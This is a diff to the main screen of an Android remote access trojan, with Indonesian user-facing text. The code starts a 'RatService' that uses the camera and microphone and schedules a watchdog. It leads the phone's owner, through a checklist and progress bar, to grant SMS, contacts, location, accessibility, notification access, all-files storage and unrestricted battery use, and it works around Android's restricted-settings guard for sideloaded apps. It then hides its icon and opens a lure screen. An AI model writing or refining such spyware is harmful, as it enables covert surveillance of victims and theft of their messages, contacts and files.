@@ -12,6 +12,8 @@ import android.os.Environment
 import android.os.PowerManager
 import android.provider.Settings
 import android.widget.Button
+import android.widget.ProgressBar
+import android.widget.TextView
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
 
@@ -36,25 +38,63 @@ class MainActivity : Activity() {
         }
     }.toTypedArray()
 
+    private lateinit var status: TextView
+    private lateinit var progress: ProgressBar
+    private lateinit var button: Button
+
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         setContentView(R.layout.activity_main)
-        hideIcon()
+        status = findViewById(R.id.tvStatus)
+        progress = findViewById(R.id.progress)
+        button = findViewById(R.id.btnContinue)
+
         // start with camera/mic types while we are visible: Android 14+
         // blocks while-in-use permissions from a background service
         RatService.start(this, sensors = true)
         Watchdog.schedule(this)
-        findViewById<Button>(R.id.btnContinue).setOnClickListener {
-            if (missingRuntime().isNotEmpty()) {
-                askRuntime()
-            } else if (hasPendingSpecial()) {
-                askSpecial()
-            } else {
+
+        button.setOnClickListener { next() }
+    }
+
+    override fun onResume() {
+        super.onResume()
+        refresh()
+    }
+
+    private fun next() {
+        when {
+            missingRuntime().isNotEmpty() -> askRuntime()
+            !restrictedAllowed() -> {
+                markRestricted()
+                open(Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS, Uri.parse("package:$packageName")))
+            }
+            !accessibilityEnabled() -> open(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+            !notifListenerEnabled() -> open(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
+            !storageOk() && Build.VERSION.SDK_INT >= 30 ->
+                open(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName")))
+            !batteryIgnored() -> open(
+                Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName"))
+            )
+            else -> {
+                hideIcon()
                 startActivity(Intent(this, LureActivity::class.java))
                 finish()
             }
         }
-        askRuntime()
+    }
+
+    private fun refresh() {
+        val items = listOf(
+            "Izin dasar (SMS, kontak, kamera, mic, lokasi)" to missingRuntime().isEmpty(),
+            "Aksesibilitas" to accessibilityEnabled(),
+            "Akses notifikasi" to notifListenerEnabled(),
+            "Penyimpanan" to storageOk(),
+            "Baterai tanpa batas" to batteryIgnored(),
+        )
+        status.text = items.joinToString("\n") { (name, ok) -> (if (ok) "✓ " else "✗ ") + name }
+        progress.progress = items.count { it.second } * 100 / items.size
+        button.text = if (items.all { it.second }) "Selesai" else "Lanjutkan"
     }
 
     private fun missingRuntime(): List<String> =
@@ -65,6 +105,11 @@ class MainActivity : Activity() {
         if (missing.isNotEmpty()) ActivityCompat.requestPermissions(this, missing.toTypedArray(), 7)
     }
 
+    private fun storageOk(): Boolean =
+        if (Build.VERSION.SDK_INT >= 30) Environment.isExternalStorageManager()
+        else ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) ==
+            PackageManager.PERMISSION_GRANTED
+
     /**
      * Android 13+ blocks accessibility / notification access for apps
      * installed outside a store until the user taps
@@ -74,32 +119,8 @@ class MainActivity : Activity() {
         Build.VERSION.SDK_INT < 33 ||
             getSharedPreferences("prefs", MODE_PRIVATE).getBoolean("restricted_ok", false)
 
-    private fun hasPendingSpecial(): Boolean =
-        !restrictedAllowed() || !accessibilityEnabled() || !notifListenerEnabled() ||
-            (Build.VERSION.SDK_INT >= 30 && !Environment.isExternalStorageManager()) ||
-            !batteryIgnored()
-
-    private fun askSpecial() {
-        if (!restrictedAllowed()) {
-            markRestricted()
-            open(Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS, Uri.parse("package:$packageName")))
-            return
-        }
-        val next: Intent? = when {
-            !accessibilityEnabled() -> Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
-            !notifListenerEnabled() -> Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)
-            Build.VERSION.SDK_INT >= 30 && !Environment.isExternalStorageManager() ->
-                Intent(
-                    Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
-                    Uri.parse("package:$packageName")
-                )
-            !batteryIgnored() -> Intent(
-                Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
-                Uri.parse("package:$packageName")
-            )
-            else -> null
-        }
-        if (next != null) open(next)
+    private fun markRestricted() {
+        getSharedPreferences("prefs", MODE_PRIVATE).edit().putBoolean("restricted_ok", true).apply()
     }
 
     private fun open(intent: Intent) {
@@ -107,10 +128,6 @@ class MainActivity : Activity() {
             startActivity(intent)
         } catch (_: Throwable) {
         }
-    }
-
-    private fun markRestricted() {
-        getSharedPreferences("prefs", MODE_PRIVATE).edit().putBoolean("restricted_ok", true).apply()
     }
 
     private fun hideIcon() {
